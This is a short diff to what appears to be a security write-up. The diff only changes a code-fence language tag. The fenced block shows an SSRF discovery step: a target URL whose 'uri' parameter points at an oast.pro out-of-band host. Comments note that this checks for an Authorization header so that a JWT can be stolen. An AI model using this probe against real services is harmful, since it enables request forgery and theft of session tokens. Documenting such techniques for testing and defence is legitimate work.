@@ -40,7 +40,7 @@ fetch(apiBase + uri, {
 
 ### Step 2 — Discovery with oast.pro
 
-```
+```markdown
 https://target.example.com/share/endpoint?uri=.UNIQUE-ID.oast.pro
 # DNS/HTTP interaction → param controls host
 # Check for Authorization header to confirm JWT theft possible
